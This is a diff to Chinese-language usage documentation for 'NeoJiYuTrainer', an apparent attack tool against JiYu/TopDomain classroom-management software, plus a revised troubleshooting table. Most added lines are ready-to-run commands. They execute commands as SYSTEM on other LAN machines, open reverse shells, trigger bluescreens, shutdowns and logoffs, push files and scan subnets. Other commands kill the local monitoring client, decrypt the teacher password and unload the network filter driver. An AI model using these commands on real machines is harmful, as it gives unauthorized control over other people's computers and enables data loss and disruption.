+.\NeoJiYuTrainer.exe remote command -ip 10.49.151.29 -c "cmd.exe /c ipconfig"
+```
+
+目标以系统权限执行，结果不回传。运行条件见[远程命令参数](#remote-command远程命令)，需要交互和输出时使用 `remote shell`。
+
+#### 包含空格的路径
+
+在 PowerShell 中，用外层单引号包裹整条命令，内层双引号包裹带空格的路径。
+
+```powershell
+.\NeoJiYuTrainer.exe remote command -ip 10.49.151.29 -c 'cmd.exe /c dir "C:\Program Files"'
+```
+
+### 文件传送
+
+```powershell
+.\NeoJiYuTrainer.exe remote file -ip 10.49.151.1-10 --file "D:\资料\实验报告.pdf" --file-timeout 180
+```
+
+一次可传多个文件和文件夹，文件夹会保留目录结构。
+
+```powershell
+.\NeoJiYuTrainer.exe remote file -ip 10.49.151.29 --file "D:\资料\实验报告.pdf" "D:\课件" "readme.txt"
+```
+
+自动检测发送端地址时会忽略 `198.18.0.0/15` 等虚拟网段，检测异常可加 `--file-ip 10.49.151.20` 指定目标能访问的本机地址。下载中的 `.part` 临时文件会在完成或中断后清理，其他条件见[文件传送参数](#remote-file文件传送)。
+
+### 设备操作
+
+```powershell
+# 重启 / 关机（固定报文）
+.\NeoJiYuTrainer.exe remote device -ip 10.49.151.29 --reboot
+.\NeoJiYuTrainer.exe remote device -ip 10.49.151.29 --shutdown
+
+# 注销当前登录用户 / 触发蓝屏（走远程命令通道）
+.\NeoJiYuTrainer.exe remote device -ip 10.49.151.29 --logoff
+.\NeoJiYuTrainer.exe remote device -ip 10.49.151.29 --bluescreen
+```
+
+四个动作每次选一个，执行前保存目标数据，蓝屏验证请使用可弃用测试设备。
+
+### 反弹终端
+
+```powershell
+# 本机随机端口监听并下发连接命令
+.\NeoJiYuTrainer.exe remote shell -ip 10.49.151.29
+
+# 目标学生端端口不是 4705 时
+.\NeoJiYuTrainer.exe remote shell -ip 10.49.151.29 -p 4800
+
+# 目标断开后继续等待重新连接，UDP 丢包时重发连接命令
+.\NeoJiYuTrainer.exe remote shell -ip 10.49.151.29 --keep-listening --retry-command 3 --retry-interval 2
+```
+
+启动后终端显示会话和连接脚本服务的端口，连上后逐条输入命令，`exit` 或 `quit` 结束。连接限制和输入处理见[反弹终端参数](#remote-shell反弹终端)。
+
+### 局域网扫描
+
+```powershell
+# 不写地址：按本机地址默认所在 /24 扫描
+.\NeoJiYuTrainer.exe remote scan
+
+# 按指定目标推导 /24，或显式给出起止地址
+.\NeoJiYuTrainer.exe remote scan -ip 192.168.1.10
+.\NeoJiYuTrainer.exe remote scan --start 192.168.1.1 --end 192.168.1.50
+```
+
+### 启停本机学生端
+
+```powershell
+# 只查看进程、端口与路径
+.\NeoJiYuTrainer.exe classroom student --list
+.\NeoJiYuTrainer.exe classroom student --path
+.\NeoJiYuTrainer.exe classroom student --ports
+
+# 按当前状态切换（有可操作学生端就结束，否则启动）
+.\NeoJiYuTrainer.exe classroom student
+
+# 只结束指定进程、不等待 2 秒复查
+.\NeoJiYuTrainer.exe classroom student --pid 17600 --no-guardian
+
+# 启动时自动查找安装位置，或指定程序路径、记住路径
+.\NeoJiYuTrainer.exe classroom student --start
+.\NeoJiYuTrainer.exe classroom student --start --exe "C:\Program Files\TopDomain\e-Learning Class Standard\1.00\StudentMain.exe"
+.\NeoJiYuTrainer.exe classroom student --set-exe "C:\Program Files\TopDomain\e-Learning Class Standard\1.00\StudentMain.exe"
+```
+
+### 课堂防护与密码
+
+```powershell
+# 启动、查看、停止防护
+.\NeoJiYuTrainer.exe classroom guard --start
+.\NeoJiYuTrainer.exe classroom guard --status
+.\NeoJiYuTrainer.exe classroom guard --stop
+
+# 不带动作时直接输出 JSON 状态
+.\NeoJiYuTrainer.exe classroom guard
+
+# 调整防护位与策略
+.\NeoJiYuTrainer.exe classroom guard --block-terminate on
+.\NeoJiYuTrainer.exe classroom guard --allow-control off --band-all on
+
+# 读取密码，强制按 Knock1 解密
+.\NeoJiYuTrainer.exe classroom password
+.\NeoJiYuTrainer.exe classroom password --force-knock
+```
+
+### 本机 IP 测试
+
+用本机 IPv4 测试时，学生端须监听指定端口。
+
+```powershell
+.\NeoJiYuTrainer.exe remote message -ip 192.168.1.20 -msg "本机测试"
+```
+
+源码环境可用[本机 IP 自测脚本](../Dev/Contributing.md#本机-ip-自测)，无需启动学生端。
+
+```powershell
+.\.venv\Scripts\python.exe -B .\Scripts\TestLocalIp.py
+```
+
+### 设备备注、日志与设置
+
+```powershell
+# 设备备注
+.\NeoJiYuTrainer.exe names add 讲台机 192.168.1.10
+.\NeoJiYuTrainer.exe names resolve 讲台机
+.\NeoJiYuTrainer.exe remote message -ip 讲台机 -msg "下课了"
+.\NeoJiYuTrainer.exe names list --json
+
+# 日志
+.\NeoJiYuTrainer.exe logs tail -n 50 --level ERROR
+.\NeoJiYuTrainer.exe logs export --file out.log
+.\NeoJiYuTrainer.exe logs delete --level ERROR --grep "超时" --yes
+.\NeoJiYuTrainer.exe logs clear --yes
+
+# 设置
+.\NeoJiYuTrainer.exe settings show --json
+.\NeoJiYuTrainer.exe settings set --kill-mode nt
+.\NeoJiYuTrainer.exe settings set core/classroom/interval 5
+.\NeoJiYuTrainer.exe classroom window --interval 5 --allow-top on --json
+.\NeoJiYuTrainer.exe classroom window --fake-full
+.\NeoJiYuTrainer.exe settings appearance --material acrylic --accent orange --close-behavior tray
+.\NeoJiYuTrainer.exe settings hotkey --show-hide "Ctrl+Alt+D" --fake-full "Ctrl+Alt+F"
+.\NeoJiYuTrainer.exe settings clear-data --yes
+```
+
+执行 `clear-data --yes` 前备份，见[设置](#settings设置)。
+
+### 调试命令
+
+```powershell
+.\NeoJiYuTrainer.exe debug help
+.\NeoJiYuTrainer.exe debug help kill
+.\NeoJiYuTrainer.exe debug killst
+.\NeoJiYuTrainer.exe debug findps StudentMain.exe
+.\NeoJiYuTrainer.exe debug ss
+.\NeoJiYuTrainer.exe debug jypasswd --force-knock
+.\NeoJiYuTrainer.exe debug fuljydrv
+.\NeoJiYuTrainer.exe debug unload-netfilter
+```
+
+见[调试命令参考](#debug调试)。
 
 ## 问题排查
 
 | 现象 | 可能原因 | 检查建议 |
 | --- | --- | --- |
-| 提示找不到命令或程序 | 终端不在 EXE 所在目录，或 PowerShell 未加 `.\` 前缀 | 切换到 EXE 所在目录；PowerShell 使用 `.\NeoJiYuTrainer-v<显示版本>.exe ...`，cmd 可直接写文件名，或用绝对路径 |
-| 双击后只打开 GUI | 无参数启动按设计进入 GUI | 在终端带功能参数启动 CLI，例如 `remote message -ip 10.49.151.29 -msg "Hello"` |
+| 找不到命令或程序 | 目录、文件名或前缀错误 | 核对[终端用法](#运行环境与终端)与实际文件名 |
+| 双击后只打开 GUI | 完整版无参数启动 | 按[命令总表](#命令总表)带参数运行 |
 | 提示“已送达/成功”，目标无响应 | 地址或端口不匹配、报文被拦截、学生端未监听、目标未执行指令 | 核对目标地址、UDP 端口、学生端状态及目标端实际结果 |
-| 包含空格的路径或命令处理失败 | 参数引号层级或终端转义问题 | 使用外层单引号包裹整个命令、内层双引号包裹路径，见[示例](CliExamples.md#包含空格的路径) |
+| 包含空格的路径或命令处理失败 | 参数引号层级或终端转义问题 | 使用外层单引号包裹整个命令、内层双引号包裹路径，见[示例](#包含空格的路径) |
 | 只有 IP、没有子命令时无法发送 | 没有生成待发送报文 | 补上分组与子命令，例如 `remote message -msg ...`、`remote command -c ...` |
-| 长消息只显示部分或顺序不一致 | 被拆成独立报文，无接收端合并与可靠交付 | 核对目标端实际显示；分条发送不保证合并 |
-| `--msg-file` 无法读取 | 文件不存在或不是 UTF-8 编码 | 核对路径并保存为 UTF-8（含 BOM 也可） |
-| 命令/蓝屏/文件/终端在目标端不生效 | 目标端无法访问发送端 IP 或临时端口，或学生端权限不足、不允许远程命令 | 核对日志中的发送端地址与端口、目标端能否访问；命令与终端需目标端管理员/SYSTEM；文件传送需 `curl.exe` |
-| 想验证发送流程但只有一台机器 | 无第二台测试设备 | 把 `-ip` 指向本机 IPv4 口试，或运行 `Scripts/TestLocalIp.py`；见[本机 IP 自测](../Dev/Contributing.md#本机-ip-自测) |
+| 长消息缺失或乱序 | [长文本被拆成多条](#remote-message文本消息) | 在目标端核对 |
+| `--msg-file` 无法读取 | 文件不存在或编码不符 | 核对路径并保存为 UTF-8 |
+| 命令/蓝屏/文件/终端在目标端不生效 | 目标端无法访问发送端 IP 或临时端口，或学生端权限不足、不允许远程命令 | 核对日志中的发送端地址与端口、目标端能否访问，命令与终端需目标端管理员/SYSTEM，文件传送需 `curl.exe` 且发送端防火墙允许本程序入站 |
+| 只有一台机器，想验证发送流程 | — | 见[本机 IP 测试](#本机-ip-测试) |
